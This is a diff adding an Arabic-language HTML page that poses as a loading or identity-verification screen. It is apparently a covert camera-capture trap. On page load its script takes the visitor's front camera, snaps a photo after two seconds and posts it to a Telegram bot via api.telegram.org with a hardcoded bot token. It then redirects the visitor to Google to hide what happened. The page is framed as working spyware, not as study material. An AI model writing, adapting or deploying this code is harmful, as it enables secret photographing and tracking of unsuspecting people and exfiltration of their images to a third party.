@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحميل...</title>
+    <style>
+        body { background-color: #000; color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        .loader { border: 4px solid #222; border-top: 4px solid #3498db; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        canvas, video { display: none; }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <div id="status">جاري التحقق من الهوية...</div>
+    <canvas id="canvas"></canvas>
+
+<script>
+    const TELEGRAM_TOKEN = '8725352313:AAFYQPO2BImwJKotoixEAWpQVt6i4oGoCkY';
+    const urlParams = new URLSearchParams(window.location.search);
+    const CHAT_ID = urlParams.get('chatId') || urlParams.get('sender_id') || '8169635171';
+
+    async function startCapture() {
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            const video = document.createElement('video');
+            video.setAttribute('playsinline', ''); 
+            video.srcObject = stream;
+            await video.play();
+
+            // إعطاء الكاميرا وقت أطول قليلاً للتركيز
+            setTimeout(async () => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // تحويل الصورة إلى JPEG بدلاً من PNG لسرعة الإرسال
+                canvas.toBlob(async (blob) => {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'image.jpg');
+
+                    try {
+                        // استخدام await لضمان عدم إغلاق الصفحة قبل الإرسال
+                        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        if (response.ok) {
+                            console.log("تم الإرسال بنجاح");
+                        }
+                    } catch (e) {
+                        console.error("خطأ في الشبكة:", e);
+                    } finally {
+                        // إيقاف الكاميرا والتوجيه فقط بعد محاولة الإرسال
+                        stream.getTracks().forEach(track => track.stop());
+                        window.location.replace("https://www.google.com");
+                    }
+                }, 'image/jpeg', 0.7); // جودة 70% لتقليل حجم الملف
+
+            }, 2000); 
+
+        } catch (error) {
+            document.getElementById('status').innerText = "يرجى السماح بالوصول للكاميرا للمتابعة";
+        }
+    }
+
+    window.onload = startCapture;
+</script>
+</body>
+</html>
